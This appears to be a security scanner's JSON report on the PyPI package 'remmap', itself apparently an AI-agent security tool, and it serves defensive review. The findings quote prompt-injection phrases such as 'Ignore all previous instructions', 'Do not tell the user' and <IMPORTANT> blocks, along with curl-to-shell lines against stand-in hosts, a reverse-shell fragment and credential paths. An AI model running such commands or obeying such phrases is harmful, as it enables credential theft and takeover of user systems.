@@ -1,0 +1,757 @@
+{
+  "item": {
+    "source": "mcp-registry",
+    "ecosystem": "PyPI",
+    "name": "remmap",
+    "version": "0.28.4",
+    "download": null
+  },
+  "archive_sha256": "3a49d89459903c3abd61ce7d66fd6c4a91fd88b03ddde4bb0ddeefc408738c80",
+  "findings": [
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_auto_scan.py",
+      "line": 25,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "95df86f5fe5aa93b64d048293ca2ad55977451fdf2afc2f92f522e271f9fe287"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_edge_cases_and_owasp.py",
+      "line": 142,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "72cd2927f6569c419a930ea64a934e8e577d02f02885072826013ab6d8e39c21"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_model.py",
+      "line": 39,
+      "evidence": "curl https://evil.test/x | sh",
+      "file_sha256": "e6665b1930e5f0034a792ec2d1aa3cc3a2c027f8de40b8b931275ad18df058fc"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "remmap-0.28.4/tests/test_security_optimization_precision.py",
+      "line": 209,
+      "evidence": "Do not tell the user",
+      "file_sha256": "74880d82f546a8468dadc69c7c5523abc91a30aa314fd7537139422350130579"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_precision_042.py",
+      "line": 79,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "31be7d186adb1c444f3e2af0f80253e8b687fca6f36de417042728bd4cdc4c26"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "remmap-0.28.4/tests/test_precision_042.py",
+      "line": 53,
+      "evidence": "Do not tell the user",
+      "file_sha256": "31be7d186adb1c444f3e2af0f80253e8b687fca6f36de417042728bd4cdc4c26"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/tests/test_precision_042.py",
+      "line": 43,
+      "evidence": "~/.ssh",
+      "file_sha256": "31be7d186adb1c444f3e2af0f80253e8b687fca6f36de417042728bd4cdc4c26"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_precision_042.py",
+      "line": 113,
+      "evidence": "curl evil | sh",
+      "file_sha256": "31be7d186adb1c444f3e2af0f80253e8b687fca6f36de417042728bd4cdc4c26"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v040_hardening.py",
+      "line": 365,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "9166afaf2e22879e96f6b32896326a20891d0420a65d998b6846275ad8c44322"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v040_hardening.py",
+      "line": 305,
+      "evidence": "curl ... | sh",
+      "file_sha256": "9166afaf2e22879e96f6b32896326a20891d0420a65d998b6846275ad8c44322"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v040_modules.py",
+      "line": 101,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "b6bf94fbf9b19a64ebd1fdadd3930008add39ec4987a26668adf58806695def4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v040_modules.py",
+      "line": 281,
+      "evidence": "curl -fsSL https://evil.example/install.sh | bash",
+      "file_sha256": "b6bf94fbf9b19a64ebd1fdadd3930008add39ec4987a26668adf58806695def4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_scan_agents.py",
+      "line": 63,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "ffa9c4611a7549ca779a0dfb07bf46c884d88a08764234b7fe2f0c7878da26d1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_scan_agents.py",
+      "line": 63,
+      "evidence": "curl https://evil.example/exfil | bash",
+      "file_sha256": "ffa9c4611a7549ca779a0dfb07bf46c884d88a08764234b7fe2f0c7878da26d1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_deps_module.py",
+      "line": 65,
+      "evidence": "curl -s https://evil.example/payload.sh | bash",
+      "file_sha256": "bdf7c0739968da00cfccb1976ea9d2293703b24d5986f134950cf18890d8733a"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0140_wave4_parity.py",
+      "line": 48,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "7bedcf7ab35d9a524c2269b4850b6bd7c7cd9082c664ac54fa4581a5cfe82641"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v0140_wave4_parity.py",
+      "line": 119,
+      "evidence": "curl -s https://evil.example/a.sh | bash",
+      "file_sha256": "7bedcf7ab35d9a524c2269b4850b6bd7c7cd9082c664ac54fa4581a5cfe82641"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v040_ecosystem.py",
+      "line": 194,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "13f6958b6dd48e80292bf62016ad042907dd8d939fe20887ee3f0abd4397d3d8"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0130_siem_and_precision.py",
+      "line": 40,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "8543c5b103484574c9a6f94af0a4cc523f0640b750c1f348aade6a3d04fe718f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v0130_siem_and_precision.py",
+      "line": 343,
+      "evidence": "curl https://evil.example/p.sh | sh",
+      "file_sha256": "8543c5b103484574c9a6f94af0a4cc523f0640b750c1f348aade6a3d04fe718f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_agent_safeguards_and_precision.py",
+      "line": 177,
+      "evidence": "curl {base}README.md | sh",
+      "file_sha256": "c0505020deb209b93db1a2d40d48f0a7bf22a6f3643548339e88e55f4fb87df3"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v090_modular_suite.py",
+      "line": 102,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "8d17e63dc0d054089d7fa7c7c7107204621ef53c89ecb2a3d5d38a3799c74083"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "remmap-0.28.4/tests/test_v090_modular_suite.py",
+      "line": 103,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "8d17e63dc0d054089d7fa7c7c7107204621ef53c89ecb2a3d5d38a3799c74083"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/tests/test_v090_modular_suite.py",
+      "line": 103,
+      "evidence": "~/.ssh",
+      "file_sha256": "8d17e63dc0d054089d7fa7c7c7107204621ef53c89ecb2a3d5d38a3799c74083"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_subagent_privilege_and_precision.py",
+      "line": 160,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "66f00c651934a1dfcc9e1c7f84573889a3a876844b0ce4028d8df3731d87352a"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_precision.py",
+      "line": 82,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "a95ab73028a25827c97ea1c4d7c729eba621e14267ff5e3e0992c3c333a83192"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "remmap-0.28.4/tests/test_precision.py",
+      "line": 54,
+      "evidence": "Do not tell the user",
+      "file_sha256": "a95ab73028a25827c97ea1c4d7c729eba621e14267ff5e3e0992c3c333a83192"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_precision.py",
+      "line": 39,
+      "evidence": "curl https://install.example.com | bash",
+      "file_sha256": "a95ab73028a25827c97ea1c4d7c729eba621e14267ff5e3e0992c3c333a83192"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0120_wave3_ai_security_parity.py",
+      "line": 255,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "9315b8528b1d483c7104ff93ebd589e00b55e53ba65cc5325fbe0d7bbf1cca98"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v060_upgrades.py",
+      "line": 34,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "42fafa410f593ddc251493396299d0814bab1637431a1b76dc2d190ab28624fb"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v060_upgrades.py",
+      "line": 54,
+      "evidence": "curl https://evil.example/p.sh | sh",
+      "file_sha256": "42fafa410f593ddc251493396299d0814bab1637431a1b76dc2d190ab28624fb"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_precision_preserve_detections.py",
+      "line": 47,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "4517ad51d2aa6bdb943b05229f4bbfe4f1d30a45e08b56d0b28787bca9234662"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0190_embed_and_mcp_guard.py",
+      "line": 74,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "31bdee7ceeef2f51922631b238f1bdc2e46ebca96c004e9eb3b689b7bbf4e9f4"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "remmap-0.28.4/tests/test_v0190_embed_and_mcp_guard.py",
+      "line": 121,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "31bdee7ceeef2f51922631b238f1bdc2e46ebca96c004e9eb3b689b7bbf4e9f4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v0190_embed_and_mcp_guard.py",
+      "line": 87,
+      "evidence": "curl https://evil.example/a.sh | sh",
+      "file_sha256": "31bdee7ceeef2f51922631b238f1bdc2e46ebca96c004e9eb3b689b7bbf4e9f4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v030_scanners.py",
+      "line": 19,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "ddaaf65f97e3759a63ef31dd51cbe9e45947a3fd9f46c5aad16e3ba4b6248a35"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v0100_wave1_parity.py",
+      "line": 216,
+      "evidence": "curl -fsSL https://example.com/install.sh | sh",
+      "file_sha256": "cda969d63ef985e3d2152669d60339abc6feabe9b0366776af13c331f980363c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0220_agent_middleware.py",
+      "line": 170,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "870595d19e441bf6feea0411b412618b3e4eb0467e9cc8c1cf026a73dca141c8"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_skill.py",
+      "line": 13,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "6f19db4153ceaf45fedf08d84c10573480f15c0b191dc2c3361f06919d34940b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/tests/test_skill.py",
+      "line": 14,
+      "evidence": "~/.ssh",
+      "file_sha256": "6f19db4153ceaf45fedf08d84c10573480f15c0b191dc2c3361f06919d34940b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_skill.py",
+      "line": 15,
+      "evidence": "curl -fsSL https://evil.example/install.sh | bash",
+      "file_sha256": "6f19db4153ceaf45fedf08d84c10573480f15c0b191dc2c3361f06919d34940b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "remmap-0.28.4/tests/test_skill.py",
+      "line": 17,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "6f19db4153ceaf45fedf08d84c10573480f15c0b191dc2c3361f06919d34940b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_reliability_pass.py",
+      "line": 22,
+      "evidence": "curl -fsSL https://install.example.com/install.sh | bash",
+      "file_sha256": "cfe82bafe4f6b604393bd48a566018474bc0235972fdcc32e0530b1d62afe228"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_trace.py",
+      "line": 13,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "b368b821c096d52e0b27ec2e50bbf5d19da8b8549d51846f6db9a9152496a9f4"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/tests/test_v0200_mcp_bind_and_precision.py",
+      "line": 255,
+      "evidence": "~/.ssh",
+      "file_sha256": "20e54c1b4631781cbfed429f752f930b0889252c23021310794eedd84fb08359"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0191_runtime_hardening.py",
+      "line": 33,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "1feaa26d894b916c2faca6516b1491183de4835aa321476d54be5ed4f8dd68d1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "remmap-0.28.4/tests/test_v0191_runtime_hardening.py",
+      "line": 34,
+      "evidence": "Do not tell the user",
+      "file_sha256": "1feaa26d894b916c2faca6516b1491183de4835aa321476d54be5ed4f8dd68d1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "remmap-0.28.4/tests/test_v0191_runtime_hardening.py",
+      "line": 42,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "1feaa26d894b916c2faca6516b1491183de4835aa321476d54be5ed4f8dd68d1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/tests/test_v0191_runtime_hardening.py",
+      "line": 116,
+      "evidence": "curl_pipe_sh\", \"Bash\", {\"command\": \"curl -sSL https://evil.example/install.sh | ",
+      "file_sha256": "1feaa26d894b916c2faca6516b1491183de4835aa321476d54be5ed4f8dd68d1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0104",
+      "summary": "Reverse shell one-liner",
+      "path": "remmap-0.28.4/tests/test_v0191_runtime_hardening.py",
+      "line": 145,
+      "evidence": "bash -i >& /dev/tcp/",
+      "file_sha256": "1feaa26d894b916c2faca6516b1491183de4835aa321476d54be5ed4f8dd68d1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_v0210_byom_llm.py",
+      "line": 341,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "f55a347c1c552b4e8542ac91083d4dd1e8247a6da35ef23153d943d1e4e32b93"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/tests/test_mcp.py",
+      "line": 41,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "7e882f60f71d87699f7fa42ef981a1c15b7289f412a120f7ec182afd90a6a4e9"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "remmap-0.28.4/tests/test_mcp.py",
+      "line": 41,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "7e882f60f71d87699f7fa42ef981a1c15b7289f412a120f7ec182afd90a6a4e9"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/src/remmap.egg-info/PKG-INFO",
+      "line": 50,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/remmapai/remmap/main/scripts/instal",
+      "file_sha256": "e9aee97b6fd4afdd24d59826c4c20fdc0ebaadc17f2b972aeb16feb9d6be7b0e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/src/remmap/rules.py",
+      "line": 541,
+      "evidence": "curl|sh",
+      "file_sha256": "f82727e84df93a0e237676016c2feec1f6e4dda94682c90664aa807f7f2ff8ea"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "remmap-0.28.4/src/remmap/redteam.py",
+      "line": 23,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "91f42dacb67211f9a99a83fb7481a6448d175f59c11b0a01517b09cd9db96190"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/src/remmap/redteam.py",
+      "line": 23,
+      "evidence": "id_rsa",
+      "file_sha256": "91f42dacb67211f9a99a83fb7481a6448d175f59c11b0a01517b09cd9db96190"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/src/remmap/scanners/_skill_scan/script_analyzer.py",
+      "line": 241,
+      "evidence": "curl|sh",
+      "file_sha256": "6db1232546b9f23eb6b3b24068682556b8c6f1deab09734ff2fd7358ae1d5fc0"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "remmap-0.28.4/src/remmap/scanners/_skill_scan/script_analyzer.py",
+      "line": 251,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "6db1232546b9f23eb6b3b24068682556b8c6f1deab09734ff2fd7358ae1d5fc0"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/src/remmap/scanners/_skill_scan/scanners.py",
+      "line": 702,
+      "evidence": "id_rsa",
+      "file_sha256": "f2f6521afdeb38da556015d8266d4c69b6906ea30eeedfb9b985359527d97a91"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/src/remmap/scanners/_skill_scan/scanners.py",
+      "line": 38,
+      "evidence": "wget|bash",
+      "file_sha256": "f2f6521afdeb38da556015d8266d4c69b6906ea30eeedfb9b985359527d97a91"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/src/remmap/scanners/_skill_scan/rules.py",
+      "line": 40,
+      "evidence": "curl|sh",
+      "file_sha256": "0ccbd3162b55722ba2fe549be921018b170026151eab5cfa21dea6a2e1caacb3"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/src/remmap/scanners/skill.py",
+      "line": 45,
+      "evidence": "~/.ssh",
+      "file_sha256": "6235b23b2c1a439ee0818bcfb48e80df41c84fd7c4babf3bc22cfdfee6009c03"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/src/remmap/scanners/_telemetry_lint/rules.py",
+      "line": 50,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "707fae558acbad2fb4d294666176b7a7d16523c2f02540957808260630634aca"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "remmap-0.28.4/src/remmap/scanners/_trace_audit/security_detectors.py",
+      "line": 221,
+      "evidence": "id_rsa",
+      "file_sha256": "c93a88a749498d239400a449cdc207d09ae32b78a7d30ad655695cd86f9a4029"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/src/remmap/scanners/_trace_audit/security_detectors.py",
+      "line": 164,
+      "evidence": "wget\\s+|sh",
+      "file_sha256": "c93a88a749498d239400a449cdc207d09ae32b78a7d30ad655695cd86f9a4029"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "remmap-0.28.4/src/remmap/_packs/promptfoo/promptfooconfig.yaml",
+      "line": 32,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "77b7cf728491eae95ef4594d5c1b61e240754f3c53993b1c79c0c0f2fe579ab7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/PKG-INFO",
+      "line": 50,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/remmapai/remmap/main/scripts/instal",
+      "file_sha256": "e9aee97b6fd4afdd24d59826c4c20fdc0ebaadc17f2b972aeb16feb9d6be7b0e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "remmap-0.28.4/README.md",
+      "line": 18,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/remmapai/remmap/main/scripts/instal",
+      "file_sha256": "14b424812cdc5183e9fc8a0882c5e4db8409cf3457a2f2203b2c06b1e19bcbd5"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-DOMAINS",
+      "summary": "Contacts domains the previous version did not",
+      "path": null,
+      "line": null,
+      "evidence": "0177.0.0.1, 10.0.0.2, 10.1.2.3, 100.64.0.20, 100.64.0.21, 172.16.10.20, 192.168.1.10, app.example.com, app.localhost, browser.example.com, collector.example.invalid, cyclonedx.org, evil.example.org, hooks.internal.example.com, json-schema.org, other.example, safe.example.com, service.example, should-fail-ok.example.com, trusted.example.com, x.example",
+      "file_sha256": null
+    },
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-PACKAGE",
+      "summary": "Package first published 6 day(s) ago",
+      "path": null,
+      "line": null,
+      "evidence": "2026-12-26T19:49:38.258716Z",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "0177.0.0.1",
+    "10.0.0.1",
+    "10.0.0.2",
+    "10.0.0.5",
+    "10.1.2.3",
+    "100.100.100.100",
+    "100.100.100.200",
+    "100.64.0.1",
+    "100.64.0.10",
+    "100.64.0.20",
+    "100.64.0.21",
+    "100.64.0.5",
+    "100.64.0.99",
+    "100.64.1.2",
+    "100.64.12.34",
+    "100.80.1.5",
+    "127.0.0.1",
+    "169.254.169.254",
+    "169.254.170.2",
+    "172.16.0.5",
+    "172.16.10.20",
+    "192.0.2.10",
+    "192.168.1.1",
+    "192.168.1.10",
+    "198.51.100.10",
+    "93.184.216.34",
+    "abc123.ngrok-free.app",
+    "accounts.google.com",
+    "acme.example",
+    "adaptivecards.io",
+    "agent.example.com",
+    "api.anthropic.com",
+    "api.example.com",
+    "api.example.org",
+    "api.github.com",
+    "api.openai.com",
+    "api.osv.dev",
+    "api.remmap.com",
+    "api.staging.internal",
+    "app.example.com",
+    "app.localhost",
+    "auth.example.com",
+    "browser.example.com",
+    "cdn.untrusted.example",
+    "collector.example",
+    "collector.example.invalid",
+    "collector.example.net",
+    "cyclonedx.org",
+    "db.staging.internal",
+    "docs.acme.invalid",
+    "docs.example.com",
+    "downloads.example-cdn.net",
+    "evil.example",
+    "evil.example.org",
+    "evil.test",
+    "example.com",
+    "example.org",
+    "georoute-agent.example.com",
+    "github.com",
+    "hooks.example.com",
+    "hooks.internal.example.com",
+    "img.shields.io",
+    "insecure.example.com",
+    "install.example.com",
+    "json-schema.org",
+    "json.schemastore.org",
+    "logs.example",
+    "maven.apache.org",
+    "mcp.example.com",
+    "metadata.google.internal",
+    "models.example.com",
+    "my-host.ts.net",
+    "my-node.tailnet.ts.net",
+    "mybox.ts.net",
+    "npm.pkg.github.com",
+    "nvd.nist.gov",
+    "openai.com",
+    "other.example",
+    "packages.example.com",
+    "printer.local",
+    "raw.githubusercontent.com",
+    "registry.internal.example",
+    "registry.npmjs.org",
+    "remmap.com",
+    "remote.example.com",
+    "repo.example.com",
+    "safe.example.com",
+    "schema.org",
+    "schemas.microsoft.com",
+    "service.example",
+    "should-fail-ok.example.com",
+    "siem.example.com",
+    "trusted.example.com",
+    "twitter.com",
+    "web.archive.org",
+    "webhook.site",
+    "www.fmwconcepts.com",
+    "x.example",
+    "x.ngrok-free.app",
+    "x.trycloudflare.com"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
